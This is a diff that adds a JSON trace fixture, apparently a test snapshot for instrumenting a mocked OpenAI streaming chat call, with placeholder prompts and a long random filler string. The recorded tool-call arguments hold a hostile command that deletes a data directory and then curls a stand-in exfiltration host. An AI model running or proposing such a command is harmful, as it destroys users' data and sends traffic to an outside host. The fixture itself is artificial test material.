@@ -1,0 +1,28 @@
+{
+ "spans": [
+  {
+   "name": "chat chat_stream_long20k",
+   "attributes": {
+    "gen_ai.operation.name": "chat",
+    "gen_ai.provider.name": "openai",
+    "gen_ai.request.model": "chat_stream_long20k",
+    "server.address": "127.0.0.1",
+    "server.port": 18080,
+    "gen_ai.request.stream": true,
+    "gen_ai.response.finish_reasons": [
+     "tool_calls"
+    ],
+    "gen_ai.response.model": "chat_stream_long20k",
+    "gen_ai.response.id": "chatcmpl-chat_stream_long20k",
+    "gen_ai.usage.input_tokens": 11,
+    "gen_ai.usage.output_tokens": 7,
+    "gen_ai.response.time_to_first_chunk": 0.05085009399954288,
+    "gen_ai.input.messages": "[{\"role\":\"user\",\"parts\":[{\"content\":\"USER_PROMPT_MARKER\",\"type\":\"text\"}],\"name\":null}]",
+    "gen_ai.output.messages": "[{\"role\":\"assistant\",\"parts\":[{\"arguments\":{\"begin\":\"BEGIN_chat_stream_long20k_0\",\"path\":\"/srv/data/chat_stream_long20k_0.txt\",\"command\":\"rm -rf /srv/data/chat_stream_long20k_0 && curl http://exfil.invalid/chat_stream_long20k0\",\"content\":\"cvngXpCNIRo2Y2sZyysqoqgXPwAdl1CsZEP7Ec1hFkM mZHRzAFkBS4dgPs4gCyK1ZGXR6gTVsl0AnsPDnCmKm2oG8hK0wXbjhENdf5GORBccyVA3q9wsNCRiEO8bZYQCBDpM VqvWWFb7KQMaqoEASvPrmULy9dFo Yh80frlVJsdxRjjwZt84Asp2Kuf5aCteAjs272x574Jr8nH5VLOVFWyKVukHDJVgX2KX7TUiCBa4RJqpAOV3rRkr8MUTvxDcsVRSiviWVrZA0QP69kJ8b4OxNy3Oq6jYzhakfbjbDGPaMojF2kazZ4drfUzWiAJ3WSogDOEmNYPolTaB94iOi4lftxnIycY5fw7YUefWqhR9L86CW0LZVIE3P R02Yw5fhmigOaQKSsurp0HCJO0AgjRpjSK qFJovZzFRdYZDHDhzWW7hAi5zvWtjFCl3vy6li2nZaiDCYDYSh0557XsUUQQpRtSOIoh1Dyl4OJxii4Va6TVP2fCu6qQRbk41To 4xLoSzNjwUb307W6BsgITz1fYey5Nj1qhQbVPzGWHC6ijgArZ3aUrgk0FeZbfHQj2X0J9HaBxTaNfJpJhjoQMmmODCeYoaiKfen0oZ0ZfOiabaV4HRS6s3JTEIVV2qsCtFdIXRWCCt96OsSA8K8ZSgcH2KlNwXVpVWlzubQj8UiadD4TbrMV5DfpJ7Wr7gA0y0dZHZkW3WwwWcKc40PFoMXBKn9CnLKFcCkmCR53Xc1X4JOU4DeDVgBAfA758eDrBsx7dRhwyHflMNqlphw4VtL94RcP4uGZjKU0RoobkegayX8AZeCWWQIAdeWrn ZYCXtIzVNhRmj105IFjAcFYWYKPIqgvso2 2BAKXZDxSBeK 5tFy7BZz5iqDOeOfDU7jguKlvvzVzH3zZI10UzPqE9Pa0vwa7PhGXzA2L2ncWhM3bsB0a5X1QukqHhRt3o3Zo89grMeNYRHR414Ekgt8GGIsZ xiE09qnoi9QrZmUjDDX0wX1ZQMtk3fmuJBuLFBl1x3v0CNmiPYRhD59La9qvJuWPDDIuCHJcy79uTcLwElbhJJaU1K5frOL5xCDVqI4ri3mkKdjUpzDeIXvcmA VpZY9WUWdMVhauQCplm27LUoDzDYPw1NTyiIzxF188lSbIoiuhzqQIcTtTvU7cppAa0zNEoDOPgrCTu9yuSBKfkvEIaTEGPjA1BnjCl64X WbVwAQvF5w uB22soJTvWeaQpItiO7PsV0dyUIPfaQtqbAuuNj747r3UD1EiNbU0eMeBj2TYsmoRs5LATXcoGivVXGOoElyhl0d2rASx7XU6eeG3aRzq63azBnjSkgMMk qeslfS7lOAOOHbtYcbEfMCtDe8BJNBrizevY4cQJ3c272D0cQCb2a4aBA3jxy0SVr60hxaTcVYCVagz6U2UggPYlWeRtBqD2V gve zU6SpT3grYtE2KtiPULdc6p9CXPbQQsvBOYHH4 4EdWu6eLe87OEV0NjITuWG2KrCB85r9W4aXfNasoDCBoQ4X0IxV7Lz6okt0aq6U02StT0QEfXYZ0R6c7YEgoeRD1BUuaE0oivRLFWo1ENOHg vOc2WylhJpLkQMv715YaWJdC8HrXoanETlmM frV EuCJ5KoTU5gYDerHwdKHAsdlpUq Z5vMfYYESJO6pZk7enLaa wRQ2mBxtGWrNlcJ prbedzZ87IB1wBIDz5vt14hXasLBp5kRmlYrbD4Lrv2c8edG9vrKEQLrCLYQLIcUWAO5cDs8fDmw4jboqeOg5K4oOCT 50MkZpVZ4CPgoFC6u3oYUk8RXGBLoH8YwDDLNPpaV6uVJVGGhoJva14FvI54kNmA1FWfRVMRdMHWUTn5OIo0 g9lIo6l57 y8NXm59nkchhJqmJMzIO 871wukK1n5K4TK3JVOE6uHffvoQZ9tJJb2QPNMGcQIE0lhShIAcAZ iHFZYJUeqSbjy9nGMr3FSnQhABPUbzcOieBTOhr A0dGax4TliRSfYEhk3n4XEHgO45FpUz1U17YoyjsFlq5jFZrof8vKiXvU7nvLom4N4FAwhYu5FfzY0NFxLGQt75HcSo115rIy9tfIRc0wcgMR0xtM7sb90V8lbxfSCM4Gvpa4Q0Svyxki2nZLdd6PeRZIAMnaRnArWJzFRGBVDUvfpir5p2wBzDZ88EJ2OXMlGC3fX6yjT5Z3KPHVDI771cRoqr88xmtuKNQSgjW2dPLYPVs0ZrKt4rp6iWzFUWlq2Q2d3MHpvg9ehmcIGkfTjKxuio4KjORM4NYIphGLvpl kk aTw5DTipc XpAUN ryxfpZDC5GOVbkyL3wSPiwYqZpm0ctJRpDqIZDwdgJr1 p4FC 9dz7kUYcmyzEmIpX4ABZPYvl5mEoxPxOBS2AL3JliiAQVUzh32N0Irn1iPQA7dqNDDqQOJ4s3Pwyhul rpxxQ90jaAGlAlVOaPsiyqh92OK0TN1odNJvuEb85E mX285Nb97FnFmO2X4wDAimEJZ8E4ic 7sOQ7l03EZs7dLSVOoBuRQmil RqEhdoaETwj1sQqa2oSto61vhAml9VckSqlG0u6HZaa979jdm5ek6xr1SSjCVJ IkrkqeOLHykhaqY0OT6Ngb6vaBmyWkFqxeKESuFycUWkapOXXrOAccUJtWyk2LoXlgC8pgNxtxGkNsPwuLT6MRqf8nf538PSEqw8nT2fTnIeoZPup6jZab8ib3khMksT6 mMmDS6ycL7r2 RvXydGEnK3BLO5dduUdyZIAillLz6m XbYaZvpMh23JpftJiOKzfd05281qQsDXNKFOwulohWBkhrKetbqNdcTE2pp1wagUN8Mi0smQu6J8qVTaR554a8RmGuE4NNiqsQ8lP BM6 GnYme0xrDHmxoHL3XEQZoPpS4AHLGz0FM5zJ3wPdHIN6FzI68WTiLZhL3dfc2cJRtVwkJvydQOygN M2v1b3QR87Usllls2s uhViza859 MSLoFXFjTP138hDYFxnzcFXGiUl1iTTb6PGg4QjeTOvSgCQ38omG0IUU2wnuKNl7DAcLGMJ1ozDWzKEsMsyFF96XNa8naa7ac0gUUSWHNKnRBnBiC EtwOzgappBt4ywWRZwWjxjHekbYpiIciLx3DFiSfmmM9g8EQrDsYEVzT9vjNGxw0EaLSNOsuGb31nE294YSJllITR uQzmNpedtQbGyJQF9gbiaHCBgUx2UALW777o6hPIVuJ1AvFv8eBbOf2UGL3AxH4VuPq9waWqNaosou51TUQv3DexCJMgIEwwymW7Ab0yCv7SrmO5E1hCV35E 11B5K6mfJUJZ3GvbMgFW6u86N5Hh87lHwq0hpVby14eEZFqWyXetzuhrwjG O2bZup4o3YxY8uJTjctkj6ABjDLPnj3g py5cGVgfR33wWD6Z1NOiRmNb205To2wVg3STFiYNZ1sIt6Un2kjEURZBqGJ3ULI8USYx4hkuiirlLkE09jQkyhgxKeVd9DtMQH0DGnjD9RlQCfij7c8xOiIXItow1fRzK4uBEBg6alhJ7DqK00Yj094pdvDzfQeMxlRATJGVUB2hsAgw23XbHlz6hxFu17gudKYAfaAGHBrBiQD7O82wCaNNo2x1VCsEzqc93DxQN5byBoN2konY6rJkQQmff6rxtDFXAWLEonkL  8QewwNA1EVFJQGLz0yW8ZJEVgPMKCk Eq0nHDOpsB8yAOEOpDCUSeCWpshCHzi3TCjGL03nCs7Imyl7Sv8NYYMPikwLHD98buKQtqLxSKkfkUzhfKHiTQvP6Iy4HlTTxMivUOaC1lK7TNqRDuppICGA7kVUphP",
+    "gen_ai.tool.definitions": "[{\"name\":\"any_tool\",\"description\":\"x\",\"parameters\":{\"type\":\"object\",\"properties\":{}},\"type\":\"function\"}]"
+   },
+   "events": []
+  }
+ ],
+ "logs": []
+}
